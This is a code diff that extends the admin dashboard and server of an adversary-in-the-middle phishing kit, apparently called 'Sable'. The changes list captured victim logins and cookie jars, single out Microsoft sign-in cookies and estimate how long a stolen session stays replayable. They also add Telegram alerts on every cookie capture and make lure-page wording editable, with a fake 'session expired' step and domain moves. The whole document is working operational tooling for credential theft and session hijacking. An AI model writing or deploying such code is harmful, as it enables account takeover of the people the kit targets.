-        '<label class="chk"><input type="checkbox" id="fReady" ' + (S.f.ready ? 'checked' : '') + '> Ready</label>' +
-        '<label class="chk"><input type="checkbox" id="fCreds" ' + (S.f.creds ? 'checked' : '') + '> Creds</label>' +
-        '<label class="chk" title="Show dashboard/telemetry sessions with no login and no cookies"><input type="checkbox" id="fNoise" ' + (S.f.noise ? 'checked' : '') + '> Junk</label>' +
-        '<select id="fSort"><option value="last_seen"' + (S.f.sort === 'last_seen' ? ' selected' : '') + '>Newest</option><option value="creds_count"' + (S.f.sort === 'creds_count' ? ' selected' : '') + '>Most creds</option><option value="cookie_count"' + (S.f.sort === 'cookie_count' ? ' selected' : '') + '>Most cookies</option></select>' +
+        '<label class="chk"><input type="checkbox" id="fReady" ' + (S.f.ready ? 'checked' : '') + '> Ready only</label>' +
+        '<label class="chk"><input type="checkbox" id="fCreds" ' + (S.f.creds ? 'checked' : '') + '> Has login</label>' +
+        '<label class="chk" title="Show dashboard/telemetry sessions with no login and no cookies"><input type="checkbox" id="fNoise" ' + (S.f.noise ? 'checked' : '') + '> Junk' + (junk ? ' (' + junk + ')' : '') + '</label>' +
+        '<select id="fSort"><option value="first_seen"' + (S.f.sort === 'first_seen' ? ' selected' : '') + '>Newest capture</option><option value="last_seen"' + (S.f.sort === 'last_seen' ? ' selected' : '') + '>Recently active</option><option value="creds_count"' + (S.f.sort === 'creds_count' ? ' selected' : '') + '>Most logins</option><option value="cookie_count"' + (S.f.sort === 'cookie_count' ? ' selected' : '') + '>Most cookies</option></select>' +
         '<button class="btn ghost sm" data-clear-all title="Delete every stored cookie jar">' + ic('cookie', 13) + 'Clear all cookies</button>' +
         '<span id="bulkBar"></span>' +
-      '</div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th style="width:32px"><input type="checkbox" id="selAll" title="Select all shown"></th><th></th><th>id</th><th class="col-opt">phishlet</th><th>account</th><th class="col-opt">ip</th><th>cookies</th><th class="col-opt">status</th><th>seen</th><th></th></tr></thead><tbody>' +
-        (rows.length ? rows.map(function (s) {
-          return '<tr class="click ' + (s.ready ? 'ready' : s.hasCreds ? 'creds' : '') + '" data-sid="' + escx(s.id) + '">' +
-            '<td><input type="checkbox" data-sel="' + escx(s.id) + '"' + (S.sel.has(s.id) ? ' checked' : '') + '></td>' +
-            '<td style="width:36px">' + avatar(s.user || s.host || s.ip || s.id, 'avatar-sm') + '</td>' +
-            '<td class="mono">' + escx(s.short) + (s.ready ? ' <span class="badge ready">READY</span>' : '') + '</td>' +
-            '<td class="col-opt">' + escx(s.phishlet) + '</td>' +
-            '<td>' + (s.user ? '<b title="' + escx(s.user) + '">' + escx(s.user) + '</b>' + (s.pass ? ' <span class="badge ok" title="password captured">pw</span>' : '') : '<span class="dim tiny">no login captured</span>') + '<div class="tiny dim">' + escx(s.host || s.ip || '—') + '</div></td>' +
-            '<td class="mono dim col-opt">' + escx(s.ip || '—') + '</td>' +
-            '<td class="mono tnum">' + (s.cookie_count || 0) + '</td>' +
-            '<td class="col-opt"><span class="badge ' + (s.hasCreds ? 'ok' : 'dim') + '">' + escx(s.status) + '</span></td>' +
-            '<td class="dim mono tnum">' + relAgo(s.last_seen) + '</td>' +
-            '<td><div class="actions"><button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + '<span class="lbl">Live</span></button><button class="btn ghost sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser (noVNC)">' + ic('window', 13) + '<span class="lbl">Browser</span></button><button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td>' +
-          '</tr>';
-        }).join('') : '<tr><td colspan="10">' + emptyState('sessions', 'No matching sessions', 'Adjust the filters or search.') + '</td></tr>') +
+      '</div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th style="width:32px"><input type="checkbox" id="selAll" title="Select all shown"></th><th></th><th>session</th><th class="col-opt">phishlet</th><th>account / host</th><th class="col-opt">ip</th><th>cookies</th><th>source</th><th>seen</th><th></th></tr></thead><tbody>' +
+        body +
       '</tbody></table></div></section>';
   }
 
@@ -1108,6 +1220,12 @@ body{-webkit-tap-highlight-color:transparent}
         '<div class="field"><label>new password</label><input id="auPass" type="text" placeholder="type a new password"></div>' +
         '<button class="btn" id="auSave">' + ic('check', 14) + 'Save credentials</button></div>' +
         '<p class="dim tiny" style="margin:12px 0 0">Stored in <code>data/admin.json</code> — overrides <code>.env</code>/<code>setup.json</code> and applies instantly (no restart).</p></div></section>' +
+      '<section class="panel"><div class="ph">' + ic('send', 16) + '<h2>Telegram alerts</h2><span class="pill" id="tgSrc">' + escx((S.tg && S.tg.source) || 'none') + '</span></div><div class="pad"><div class="tools">' +
+        '<div class="field"><label>chat id</label><input id="tgChat" inputmode="numeric" placeholder="e.g. 123456789" value="' + escx((S.tg && S.tg.chatId) || '') + '"></div>' +
+        '<div class="field"><label>bot token</label><input id="tgToken" class="mono" placeholder="123456:ABC-…" type="password" value="' + escx((S.tg && S.tg.token) || '') + '"></div>' +
+        '<button class="btn" id="tgSave">' + ic('send', 14) + 'Send test / save</button>' +
+        '</div>' +
+        '<p class="dim tiny" style="margin:12px 0 0">Sends a message on every <b>cookie</b> capture. Stored in <code>data/admin.json</code> — overrides <code>.env</code>. Bot: <a href="https://t.me/BOTS_API" target="_blank" rel="noreferrer">BotFather</a> → create a bot, then message it to open your chat id.</p></div></section>' +
       '<section class="panel"><div class="ph">' + ic('globe', 16) + '<h2>Setup</h2></div><div class="pad"><div class="kv">' +
         '<span class="k">base domain</span><span class="v mono">' + escx(BOOT.baseDomain) + '</span>' +
         '<span class="k">cert mode</span><span class="v">' + escx(BOOT.setup.certMode || '—') + '</span>' +
@@ -1259,7 +1377,7 @@ body{-webkit-tap-highlight-color:transparent}
     var jar = d.latestCookies, cookies = (jar && jar.cookies) || [];
     var who = d.user || ('Session ' + String(d.id).slice(0, 8));
     $('#drawerTitle').textContent = who;
-    $('#drawerSub').textContent = escx(d.phishlet || '') + ' · ' + String(d.id).slice(0, 12) + '…' + (d.ready ? ' · READY' : '') + (d.pass ? ' · pw captured' : '');
+    $('#drawerSub').textContent = String(d.phishlet || '') + ' · ' + String(d.host || '—') + ' · ' + String(d.ip || '—') + ' · ' + String(d.id).slice(0, 12) + '…' + (d.ready ? ' · READY' : '') + (d.pass ? ' · pw captured' : '') + (d.replayed ? '' : ' · NEW');
     $('#drawerAv').outerHTML = avatar(d.user || d.host || d.id, 'avatar-sm').replace('class="avatar-sm"', 'class="avatar-sm" id="drawerAv"');
     var tabsHtml = '<div class="tabs"><button data-tab="overview" class="' + (S.tab === 'overview' ? 'active' : '') + '">Overview</button><button data-tab="cookies" class="' + (S.tab === 'cookies' ? 'active' : '') + '">Cookies <span class="dim">' + cookies.length + '</span></button><button data-tab="meta" class="' + (S.tab === 'meta' ? 'active' : '') + '">Details</button></div>';
     var body = '';
@@ -1267,26 +1385,38 @@ body{-webkit-tap-highlight-color:transparent}
       body = '<div class="sec-h">' + ic('key', 13) + 'Logins</div>' + credsBlock(d.credentials) +
         '<div class="sec-h">' + ic('layers', 13) + 'Session artefacts</div>' + ((d.sessionArtefacts || []).length ? (d.sessionArtefacts || []).map(function (a) { return '<span class="badge ok">' + escx(a.name) + '</span>'; }).join(' ') : '<span class="dim tiny">none</span>') +
         ((d.warnings || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Warnings</div>' + (d.warnings || []).map(function (w) { return '<div class="warnline">' + ic('shield', 14) + '<div><b>' + escx(w.title || w.code || w) + '</b>' + (w.detail ? '<div class="tiny">' + escx(w.detail) + '</div>' : '') + '</div></div>'; }).join('') : '') +
-        '<div class="sec-h">' + ic('clock', 13) + 'Timeline</div><div class="kv"><span class="k">first seen</span><span class="v">' + clock(d.first_seen) + '</span><span class="k">last seen</span><span class="v">' + clock(d.last_seen) + '</span></div>';
+        '<div class="sec-h">' + ic('clock', 13) + 'Timeline</div><div class="kv"><span class="k">first seen</span><span class="v">' + clock(d.first_seen) + '</span><span class="k">last activity</span><span class="v">' + clock(d.last_activity || d.first_seen) + '</span></div>';
     } else if (S.tab === 'cookies') {
-      // Split the jar: the SSO cookies are what actually logs you in; the rest
-      // (ClientId, telemetry, per-request nonces) are things the app or Microsoft
-      // issue on their own, and a replay adds a few of them each time. Grouping
-      // them stops a working session looking like it is filling up with garbage.
-      // SSO cookie names per provider; everything else is app-issued.
+      // Sign-in cookies first: those are what actually opens the mailbox. The rest
+      // are app-issued and re-created constantly, so they collapse. Every row
+      // carries its lifetime so "when does this die" is answered, not guessed.
       var SSO = /^(ESTSAUTH|MSPAuth|MSPProf|RPSSecAuth|RpsAuth|A1S?$|T$|Y$|SAPISID|__Secure-|__Host-|fpc$|stsservicecookie$|x-ms-gateway-slice$)/i;
       var isAuth = function (c) { return SSO.test(c.name); };
       var auth = cookies.filter(isAuth);
       var other = cookies.filter(function (c) { return !isAuth(c); });
+      var base = (jar && jar.at) || Date.now();
+      // The jar is only as good as its shortest-lived sign-in cookie.
+      var shortest = null;
+      auth.forEach(function (c) { var e = cookieExpiry(c, base); if (e != null && (shortest === null || e < shortest)) shortest = e; });
       var row2 = function (c) {
         var flags = [c.httpOnly && 'HttpOnly', c.secure && 'Secure', c.sameSite && 'SameSite=' + c.sameSite].filter(Boolean).map(function (f) { return '<span class="badge">' + escx(f) + '</span>'; }).join('');
-        return '<div class="cookie"><b>' + escx(c.name) + '</b> = ' + escx(c.value) + '<div style="margin-top:6px">' + flags + ' <span class="badge dim" title="set by ' + escx(c.origHost || '') + '">' + escx(c.domain || 'host-only') + ' · ' + escx(c.path || '/') + '</span> <button class="btn ghost sm" data-copy="' + escx(c.name + '=' + c.value) + '">' + ic('copy', 12) + '</button></div></div>';
+        var val = String(c.value || '');
+        var shown = val.length > 120 ? escx(val.slice(0, 120)) + '…' : escx(val);
+        return '<div class="cookie"><b>' + escx(c.name) + '</b> = <span title="' + escx(val) + '">' + shown + '</span>' +
+          '<div style="margin-top:6px;display:flex;gap:6px;flex-wrap:wrap;align-items:center">' + expiryChip(c, base) + flags +
+          '<span class="badge dim" title="set by ' + escx(c.origHost || '') + '">' + escx(c.domain || 'host-only') + ' · ' + escx(c.path || '/') + '</span>' +
+          '<button class="btn ghost sm" data-copy="' + escx(c.name + '=' + c.value) + '">' + ic('copy', 12) + '</button></div></div>';
       };
-      body = '<div class="sec-h">' + ic('cookie', 13) + 'Cookie jar' + (d.user ? ' · ' + escx(d.user) : '') + (jar ? ' · ' + clock(jar.at) : '') + '</div>' +
+      body = '<div class="sec-h">' + ic('cookie', 13) + 'Cookie jar' + (d.user ? ' · ' + escx(d.user) : '') + (d.first_seen ? ' · captured ' + clock(d.first_seen) : '') + '</div>' +
         (cookies.length
-          ? '<div class="tiny dim" style="margin:-2px 0 10px">' + auth.length + ' sign-in cookie(s), ' + other.length + ' issued by the app. New ones appearing after a replay is normal - Microsoft re-issues its own.' + (jar && /response/.test(jar.reason || '') ? ' The latest jar was touched by a replay.' : '') + '</div>' +
+          ? '<div class="tiny dim" style="margin:-2px 0 10px">' + auth.length + ' sign-in cookie(s), ' + other.length + ' app-issued. ' +
+              (shortest ? 'Jar usable for about <b>' + relFuture(shortest) + '</b> (shortest sign-in cookie).' : 'No captured expiry - a replay plants one.') +
+              (jar && jar.reason === 'keepalive' ? ' Silently refreshed ' + relAgo(jar.at) + ' - the capture date above is unchanged.'
+                : jar && /response/.test(jar.reason || '') ? ' Jar updated by a replay at ' + clock(jar.at) + '.'
+                : jar && jar.at ? ' Snapshot ' + relAgo(jar.at) + '.' : '') +
+            '</div>' +
             (auth.length ? auth.map(row2).join('') : '<div class="dim tiny">No sign-in cookies (this session cannot replay yet).</div>') +
-            (other.length ? '<details style="margin-top:12px"><summary class="tiny dim" style="cursor:pointer">Other cookies (' + other.length + ')</summary>' + other.map(row2).join('') + '</details>' : '')
+            (other.length ? '<details style="margin-top:12px"><summary class="tiny dim" style="cursor:pointer">App-issued cookies (' + other.length + ')</summary>' + other.map(row2).join('') + '</details>' : '')
           : '<div class="dim tiny">No cookie snapshot yet.</div>');
     } else {
       body = '<div class="sec-h">' + ic('sessions', 13) + 'Session</div><div class="kv">' +
@@ -1390,18 +1520,58 @@ body{-webkit-tap-highlight-color:transparent}
       '<div class="field" style="margin-bottom:12px"><label>link lifetime (minutes)</label><input id="gwETtl" type="number" min="1" value="' + Math.max(1, Math.round((g.ttlMs || 300000) / 60000)) + '"></div>' +
       '<label class="chk" style="margin-bottom:12px;display:block"><input type="checkbox" id="gwEActive" ' + (g.active ? 'checked' : '') + '> enabled</label>' +
       '<label class="chk" style="margin-bottom:12px;display:block"><input type="checkbox" id="gwEReauth" ' + (g.reauth ? 'checked' : '') + '> "session expired" step before opening</label>' +
+      (function () {
+        const fields = g.fields || [];
+        const head = '<div class="field" style="margin-bottom:6px"><label>page wording</label></div>';
+        if (!fields.length) {
+          return head + '<div class="tiny dim" style="margin-bottom:12px">This page has no editable words yet.' +
+            ' <button class="btn ghost" id="gwAdopt" style="margin-left:6px">Make editable</button></div>';
+        }
+        return head + '<div class="gwf">' + fields.map(function (f) {
+          const val = (g.vars && g.vars[f.key]) || '';
+          return '<div class="field" style="margin-bottom:10px"><label>' + escx(f.key) + '</label>' +
+            '<input data-gwf="' + escx(f.key) + '" value="' + escx(val) + '" placeholder="' + escx(f.default) + '"></div>';
+        }).join('') + '</div>' +
+          '<div class="tiny dim" style="margin:-4px 0 12px">Blank restores the page&rsquo;s own wording.</div>';
+      })() +
       '<div class="field" style="margin-bottom:12px"><label>page HTML</label><textarea id="gwEHtml" rows="14" class="mono" style="width:100%">' + escx(g.html) + '</textarea></div>' +
       '<div class="row" style="flex-wrap:wrap"><button class="btn ghost" data-close>Cancel</button>' +
-        '<a class="btn ghost" href="/api/gateway/preview/' + escx(g.id) + '" target="_blank" rel="noreferrer">Preview</a>' +
+        '<button class="btn ghost" id="gwPreview">Preview</button>' +
         '<button class="btn ghost" id="gwMoveBtn">' + ic('globe', 14) + 'Move to new domain</button>' +
         '<button class="btn danger" id="gwDelBtn">' + ic('trash', 14) + '</button>' +
         '<button class="btn" id="gwSave">Save</button></div>');
+    function gwDraft() {
+      const vars = {};
+      document.querySelectorAll('[data-gwf]').forEach(function (i) { vars[i.getAttribute('data-gwf')] = i.value; });
+      return { html: $('#gwEHtml').value, vars: vars };
+    }
+    const adoptBtn = $('#gwAdopt');
+    if (adoptBtn) adoptBtn.addEventListener('click', async function () {
+      try {
+        const r = await api('/api/gateway/' + encodeURIComponent(g.id) + '/adopt', { method: 'POST' });
+        if (!r.changed) return toast('No known wording on this page', 'bad');
+        closeModal(); await refreshGateways(); lastSig = ''; render(true);
+        const fresh = (S.gateways || []).find(function (x) { return x.id === g.id; });
+        if (fresh) gwEditModal(fresh);
+      } catch (e) { toast('Adopt failed', 'bad', e.message); }
+    });
+    $('#gwPreview').addEventListener('click', async function () {
+      const d = gwDraft();
+      const w = window.open('', '_blank');
+      try {
+        const html = await api('/api/gateway/preview/' + encodeURIComponent(g.id), {
+          method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify(d)
+        });
+        if (w) { w.document.write(typeof html === 'string' ? html : JSON.stringify(html)); w.document.close(); }
+      } catch (e) { if (w) w.close(); toast('Preview failed', 'bad', e.message); }
+    });
     $('#gwSave').addEventListener('click', async function () {
       try {
+        const d = gwDraft();
         await api('/api/gateway/' + encodeURIComponent(g.id), {
           method: 'POST', headers: { 'content-type': 'application/json' },
           body: JSON.stringify({
-            name: $('#gwEName').value, html: $('#gwEHtml').value, destMode: $('#gwEMode').value,
+            name: $('#gwEName').value, html: d.html, vars: d.vars, destMode: $('#gwEMode').value,
             destUrl: $('#gwEUrl').value, ttlMs: (Number($('#gwETtl').value) || 5) * 60000,
             active: $('#gwEActive').checked, reauth: $('#gwEReauth').checked
           })
@@ -1459,6 +1629,8 @@ body{-webkit-tap-highlight-color:transparent}
       // authorize is blocked (net::ERR_BLOCKED_BY_CLIENT) and Outlook falls back
       // to the marketing page. A referer-less open always works.
       window.open(r.url, '_blank', 'noreferrer');
+      await refreshSessions();
+      lastSig = ''; render(true);
     } catch (e) { toast('Open live failed', 'bad', e.message); }
   }
   async function copyLive(id) {
@@ -1469,6 +1641,8 @@ body{-webkit-tap-highlight-color:transparent}
       var r = await api('/api/live/' + encodeURIComponent(id) + '?copy=1', { method: 'POST' });
       copy(r.url, 'Live link copied');
       toast('Paste it in the container you want', 'ok', (r.cookieCount || 0) + ' cookies · valid ' + Math.round((r.expiresInMs || 0) / 1000) + 's');
+      await refreshSessions();
+      lastSig = ''; render(true);
     } catch (e) { toast('Copy live link failed', 'bad', e.message); }
   }
   async function refreshCookies(id) {
@@ -1510,15 +1684,16 @@ body{-webkit-tap-highlight-color:transparent}
   async function refreshDc() { try { S.dc = await api('/api/dc.json'); } catch (e) {} }
   async function refreshClaims() { try { S.claims = await api('/api/claims.json'); } catch (e) {} }
   async function refreshBurn() { try { S.burn = await api('/api/burn.json'); } catch (e) {} }
+  async function refreshTelegram() { try { S.tg = await api('/api/admin/telegram/status'); } catch (e) { S.tg = { chatId: '', token: '', source: 'none' }; } }
   async function bootstrapData() {
-    await Promise.all([refreshSessions(), refreshStatus(), refreshLures(), refreshPhishlets(), refreshCerts(), refreshDc(), refreshLogs(), refreshClaims(), refreshBurn()]);
+    await Promise.all([refreshSessions(), refreshStatus(), refreshLures(), refreshPhishlets(), refreshCerts(), refreshDc(), refreshLogs(), refreshClaims(), refreshBurn(), refreshTelegram()]);
     render();
   }
   async function tick() {
     if (S.paused) return;
     await refreshSessions(); await refreshStatus();
     if (S.view !== 'live') await refreshBurn();
-    if (S.view === 'sessions' || S.view === 'overview' || S.view === 'burn') render(); else renderChrome();
+    if (S.view === 'sessions' || S.view === 'overview' || S.view === 'burn') { render(); paintAges(); } else renderChrome();
     if (S.view === 'logs' && $('#logFollow') && $('#logFollow').checked) { await refreshLogs(); repaint(); }
     if (S.view === 'live') { await refreshClaims(); renderClaims(); }
   }
@@ -1752,6 +1927,8 @@ body{-webkit-tap-highlight-color:transparent}
     }
     var dl = t.closest && t.closest('[data-del]'); if (dl) { ev.preventDefault(); var did = dl.dataset.del; return confirmModal('Delete session?', 'Removes this capture and its jars.', async function () { try { await api('/api/session/' + encodeURIComponent(did) + '/delete', { method: 'POST' }); S.sessions = S.sessions.filter(function (s) { return s.id !== did; }); if (S.drawer === did) closeDrawer(); toast('Session deleted', 'ok'); render(); } catch (e) { toast('Delete failed', 'bad', e.message); } }); }
     var dcm = t.closest && t.closest('[data-dcmail]'); if (dcm) { ev.preventDefault(); return dcMail(dcm.dataset.dcmail); }
+    var ex = t.closest && t.closest('[data-expand]');
+    if (ex) { ev.preventDefault(); var ek = ex.dataset.expand; if (S.expand.has(ek)) S.expand.delete(ek); else S.expand.add(ek); lastSig = ''; return render(true); }
     var row = t.closest && t.closest('tr[data-sid]'); if (row && !t.closest('button') && !t.closest('a')) return openSession(row.dataset.sid);
     if (t.closest && t.closest('#mintBtn')) return mintModal();
     if (t.closest && t.closest('#resetClaims')) { api('/claims/reset', { method: 'POST' }).then(function () { toast('Queue reset', 'ok'); refreshClaims().then(renderClaims); }); return; }
@@ -1768,6 +1945,15 @@ body{-webkit-tap-highlight-color:transparent}
       if (!p) { toast('Enter a password', 'warn'); return; }
       api('/api/admin/creds', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ user: u, pass: p }) })
         .then(function () { try { localStorage.setItem('sable_auth', b64(u + ':' + p)); } catch (e) {} var s = $('#auSrc'); if (s) s.textContent = 'admin.json'; var pw = $('#auPass'); if (pw) pw.value = ''; toast('Credentials updated', 'ok'); })
+        .catch(function (e) { toast('Save failed', 'bad', e.message); });
+      return;
+    }
+    if (t.closest && t.closest('#tgSave')) {
+      var tc = ($('#tgChat').value || '').trim();
+      var tt = ($('#tgToken').value || '').trim();
+      if (!tc || !tt) { toast('Enter a chat id and bot token', 'warn'); return; }
+      api('/api/admin/telegram', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ chatId: tc, token: tt }) })
+        .then(function (r) { try { S.tg = { chatId: tc, token: tt, source: 'admin.json' }; } catch (e) {} refreshTelegram(); render(); toast(r && r.tested ? 'Saved — test message sent' : 'Saved — check the token/chat if no test message arrived', r && r.tested ? 'ok' : 'warn'); })
         .catch(function (e) { toast('Save failed', 'bad', e.message); });
       return;
     }
@@ -1976,6 +2162,27 @@ const admin = http.createServer(async (req, res) => {
     }));
   }
   if (u.pathname === '/api/admin.json') return json({ user: ADMIN_USER, hasPass: !!ADMIN_PASS, source: ADMIN_PASS_SRC });
+  if (u.pathname === '/api/admin/telegram') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    const chatId = String(b.chatId || '').trim();
+    const token = String(b.token || '').trim();
+    try {
+      fs.mkdirSync(DATA, { recursive: true });
+      fs.writeFileSync(ADMIN_FILE, JSON.stringify(Object.assign({}, adminFile, { telegram: { chatId, token } }), null, 2), { mode: 0o600 });
+      adminFile = { ...adminFile, telegram: { chatId, token } };
+      // Apply to the running engine immediately (fields are read once at boot).
+      engine.telegramChatId = chatId;
+      engine.telegramToken = token;
+      engine.telegramEnabled = !!(chatId && token);
+      let tested = false;
+      if (chatId && token) {
+        try { tested = !!(await sendTelegram({ chatId, token, text: '🔔 Sable: Telegram alerts connected' })).ok; } catch (e) { tested = false; }
+      }
+      console.log(`${ts()} [admin] telegram alerts updated (chat ${chatId ? String(chatId).slice(0, 6) + '…' : 'unset'}, test ${tested ? 'ok' : 'skipped'})`);
+      return json({ ok: true, chatId, tested, source: 'admin.json' });
+    } catch (e) { return json({ error: e.message }, 500); }
+  }
+  if (u.pathname === '/api/admin/telegram/status') return json({ chatId: engine.telegramChatId || '', token: engine.telegramToken || '', source: adminFile.telegram ? 'admin.json' : ((process.env.SABLE_TELEGRAM_TOKEN || process.env.AITM_TELEGRAM_TOKEN) ? '.env' : 'none') });
   if (u.pathname === '/api/admin/creds') {
     const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
     const user = String(b.user || ADMIN_USER).trim() || 'admin';
@@ -2025,18 +2232,31 @@ const admin = http.createServer(async (req, res) => {
     const id = decodeURIComponent(u.pathname.slice('/api/gateway/preview/'.length));
     const gw = engine.db.getGateway(id);
     if (!gw) return json({ error: 'unknown gateway' }, 404);
+    // POST previews a draft (fields + html as typed); GET previews what is saved.
+    if (req.method === 'POST') {
+      const b = await bodyJson();
+      try {
+        const page = engine.previewGateway(id, b.html, b.vars);
+        return send(200, 'text/html; charset=utf-8', page.html);
+      } catch (err) { return json({ error: err.message }, 400); }
+    }
     const page = engine.gatewayPage(gw);
     return send(200, 'text/html; charset=utf-8', page.html);
   }
   if (u.pathname.startsWith('/api/gateway/')) {
     const rest = u.pathname.slice('/api/gateway/'.length);
-    const id = decodeURIComponent(rest.replace(/\/(delete|move)$/, ''));
+    const id = decodeURIComponent(rest.replace(/\/(delete|move|adopt)$/, ''));
     try {
       if (rest.endsWith('/delete')) { engine.deleteGateway(id); console.log(`${ts()} [admin] gateway ${id} deleted`); return json({ ok: true }); }
       if (rest.endsWith('/move')) {
         const b = await bodyJson();
         const r = await engine.moveGateway(id, b.host);
         console.log(`${ts()} [admin] gateway ${id} moved to ${b.host}: ${r.notes.join(' | ')}`);
+        return json(r);
+      }
+      if (rest.endsWith('/adopt')) {
+        const r = engine.adoptGatewayFields(id);
+        console.log(`${ts()} [admin] gateway ${id} fields adopted: ${r.changed}`);
         return json(r);
       }
       const b = await bodyJson();
